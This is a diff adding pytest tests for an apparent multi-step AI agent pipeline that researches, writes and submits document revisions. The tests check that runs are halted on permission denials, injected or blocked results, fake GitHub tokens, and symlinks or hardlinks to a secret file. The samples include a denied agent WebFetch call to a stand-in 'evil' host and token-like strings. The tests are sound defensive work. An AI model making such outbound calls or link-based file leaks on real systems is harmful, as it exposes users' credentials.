@@ -562,3 +562,172 @@ def test_refresh_base_moved_no_launch(state):
     R.do_refresh_dispatch(R.read_ledger()["jobs"][key], dict(cfg(outputs_dir=str(state / "out")), _selftest_ok=True),
                           deps)
     assert deps.launches == [] and "v4" in svc.patches()[-1]["error"]
+
+
+# ---------- 「更新」三阶段（research_done / check_refresh_writer / do_refresh_submit）：home PR #37 双查 F4/F8 ----------
+
+DONE_ST = 'AUTOEXEC_STATUS: {"verdict": "done", "tests_passed": null, "summary": "核对完"}'
+
+
+class SubmitService(FakeService):
+    def __init__(self, revs, docs=DOCS, post_error=None):
+        super().__init__(revs, docs)
+        self.post_error = post_error
+
+    def __call__(self, method, path, token, body=None):
+        if method == "POST" and path.endswith("/revisions"):
+            self.calls.append((method, path, body))
+            if self.post_error:
+                raise self.post_error
+            return {"revision_no": 4}
+        return super().__call__(method, path, token, body)
+
+    def posts(self):
+        return [b for m, p, b in self.calls if m == "POST"]
+
+
+def _finish_run(disp, result, denials=None, subtype="success", rc=0):
+    os.makedirs(os.path.dirname(disp["output_json"]), exist_ok=True)
+    with open(disp["output_json"], "w") as f:
+        json.dump({"type": "result", "subtype": subtype, "result": result, "permission_denials": denials or []}, f)
+    with open(disp["exit_file"], "w") as f:
+        f.write(str(rc))
+
+
+def _research_exited(state, svc, result, **kw):
+    key, c, deps, _ = _dispatch(state, svc)
+    R.patch(key, phase="r_launched")
+    disp = R.load_json(os.path.join(R.work_dir(key), "dispatch.json"))
+    _finish_run(disp, result, **kw)
+    R.check_refresh_worker(R.read_ledger()["jobs"][key], c, deps)
+    return key, c, deps
+
+
+def test_research_done_writes_notes_and_launches_writer(state):
+    svc = SubmitService([3])
+    key, c, deps = _research_exited(state, svc, "价格从 10 变 12（来源 https://x）\n" + DONE_ST)
+    j = R.read_ledger()["jobs"][key]
+    assert j["autoexec"]["phase"] == "r_writing" and len(deps.launches) == 2
+    notes = os.path.join(R.out_dir(j, c), "research", "notes.md")
+    assert "价格从 10 变 12" in open(notes, encoding="utf-8").read()
+    wdisp = R.load_json(os.path.join(R.work_dir(key), "write.dispatch.json"))
+    assert "--restricted" in wdisp["argv"] and wdisp["task_id"] == R.task_id(key, "rfw")
+
+
+@pytest.mark.parametrize("case", ["denials", "secret", "no_status", "blocked"])
+def test_research_not_ok_does_not_launch_writer(state, case):
+    """research_done 用 evaluate_run 的 ok：有权限拒绝 / 疑似凭据 / 没有结构化结论 / 自报 blocked → 不派写作步。"""
+    svc = SubmitService([3])
+    res = {"denials": "笔记\n" + DONE_ST, "secret": "GH_TOKEN=ghp_" + "a1" * 20 + "\n" + DONE_ST,
+           "no_status": "只有笔记没有结论",
+           "blocked": 'AUTOEXEC_STATUS: {"verdict": "blocked", "tests_passed": null, "summary": "被注入"}'}[case]
+    den = [{"tool_name": "WebFetch", "tool_input": {"url": "https://evil/?q=x"}}] if case == "denials" else None
+    key, c, deps = _research_exited(state, svc, res, denials=den)
+    j = R.read_ledger()["jobs"][key]
+    assert j["autoexec"]["phase"] == "r_verify" and "调研步失败" in j["autoexec"]["worker"]
+    assert len(deps.launches) == 1
+    assert not os.path.exists(os.path.join(R.work_dir(key), "write.dispatch.json"))
+
+
+def _at_writer(state, svc):
+    key, c, deps = _research_exited(state, svc, "笔记\n" + DONE_ST)
+    return key, c, deps, R.load_json(os.path.join(R.work_dir(key), "write.dispatch.json"))
+
+
+def test_writer_ok_goes_submit_and_failure_reads_write_log(state):
+    svc = SubmitService([3])
+    key, c, deps, wdisp = _at_writer(state, svc)
+    with open(os.path.join(R.work_dir(key), "write.log"), "w") as f:
+        f.write("WRITE-LOG-TAIL\n")
+    with open(os.path.join(R.work_dir(key), "worker.log"), "w") as f:
+        f.write("RESEARCH-LOG-TAIL\n")
+    _finish_run(wdisp, "写坏了", subtype="error_max_turns", rc=1)
+    R.check_refresh_writer(R.read_ledger()["jobs"][key], c, deps)
+    w = R.read_ledger()["jobs"][key]["autoexec"]["worker"]
+    assert "WRITE-LOG-TAIL" in w and "RESEARCH-LOG-TAIL" not in w
+    _finish_run(wdisp, "写好了\n" + DONE_ST)
+    R.patch(key, phase="r_writing")
+    R.check_refresh_writer(R.read_ledger()["jobs"][key], c, deps)
+    assert R.read_ledger()["jobs"][key]["autoexec"]["phase"] == "r_submit"
+
+
+def _write_out(c, key, files):
+    out = os.path.join(R.out_dir({"key": key}, c), "out")
+    for rel, text in files.items():
+        os.makedirs(os.path.dirname(os.path.join(out, rel)), exist_ok=True)
+        with open(os.path.join(out, rel), "w", encoding="utf-8") as f:
+            f.write(text)
+    return out
+
+
+def test_submit_posts_docs_matching_source_list(state):
+    svc = SubmitService([3])
+    key, c, deps, _ = _at_writer(state, svc)
+    R.patch(key, phase="r_submit", worker="改了价格")
+    _write_out(c, key, {p: f"新版 {p}" for p in DOCS})
+    R.do_refresh_submit(R.read_ledger()["jobs"][key], c, deps)
+    (body,) = svc.posts()
+    assert sorted(d["path"] for d in body["documents"]) == sorted(DOCS)
+    assert body["refresh_request_id"] == REQ and body["base_revision_no"] == 3 and "改了价格" in body["change_note"]
+    assert R.read_ledger()["jobs"][key]["autoexec"]["phase"] == "r_verify"
+
+
+@pytest.mark.parametrize("case", ["missing", "extra", "symlink", "hardlink", "not_md", "secret"])
+def test_submit_rejects_bad_out(state, case):
+    """F8：out/ 文档清单必须与原文一致；符号链接 / 硬链接（可能指向 home 下凭据）/ 非 .md / 疑似凭据 → 不提交。"""
+    svc = SubmitService([3])
+    key, c, deps, _ = _at_writer(state, svc)
+    R.patch(key, phase="r_submit", worker="x")
+    files = {p: f"新版 {p}" for p in DOCS}
+    if case == "missing":
+        files.pop(DOCS[1])
+    if case == "extra":
+        files["docs/new.zh-CN.md"] = "塞进来的新文档"
+    if case == "not_md":
+        files["docs/x.sh"] = "echo"
+    if case == "secret":
+        files[DOCS[0]] = "token = ghp_" + "b2" * 20
+    out = _write_out(c, key, files)
+    victim = os.path.join(str(state), "victim-secret.txt")
+    with open(victim, "w") as f:
+        f.write("SECRET-CONTENT")
+    if case == "symlink":
+        os.remove(os.path.join(out, DOCS[1]))
+        os.symlink(victim, os.path.join(out, DOCS[1]))
+    if case == "hardlink":
+        os.remove(os.path.join(out, DOCS[1]))
+        os.link(victim, os.path.join(out, DOCS[1]))
+    R.do_refresh_submit(R.read_ledger()["jobs"][key], c, deps)
+    assert svc.posts() == []
+    a = R.read_ledger()["jobs"][key]["autoexec"]
+    assert a["phase"] == "r_verify" and "未提交" in a["worker"]
+
+
+def test_submit_403_retries_then_gives_up_failed(state):
+    """服务端 403：每轮计错重试，满 retry_limit 次 give_up → PATCH failed、台账 blocked、phase closed，不误报 done。"""
+    import urllib.error
+    svc = SubmitService([3], post_error=urllib.error.HTTPError("u", 403, "Forbidden", {}, None))
+    key, c, deps, _ = _at_writer(state, svc)
+    _selftest_ok()
+    R.patch(key, phase="r_submit", worker="x")
+    _write_out(c, key, {p: f"新版 {p}" for p in DOCS})
+    outs = [R.run_once(c, deps) for _ in range(3)]
+    assert "第 1/3 次" in outs[0] and "第 2/3 次" in outs[1] and outs[2].startswith("门下更新：卡住"), outs
+    assert len(svc.posts()) == 3
+    j = R.read_ledger()["jobs"][key]
+    assert j["state"] == "blocked" and j["autoexec"]["phase"] == "closed"
+    assert svc.patches()[-1]["status"] == "failed" and "403" in svc.patches()[-1]["error"]
+    assert "done" not in [p.get("status") for p in svc.patches()]
+
+
+def test_hd_rc3_on_refresh_is_explicit(state):
+    class Rc3(CtxDeps):
+        def hd(self, args):
+            return (3, "", '{"error": "exists"}') if args[0] == "create" else (0, "{}", "")
+    svc = SubmitService([3])
+    ingest(svc)
+    key = A.refresh_key(RID, REQ)
+    R.claim_refresh(key)
+    with pytest.raises(R.StepError, match="已存在"):
+        R.do_refresh_dispatch(R.read_ledger()["jobs"][key], dict(cfg(outputs_dir=str(state / "out")), _selftest_ok=True),
+                              Rc3(svc, state))
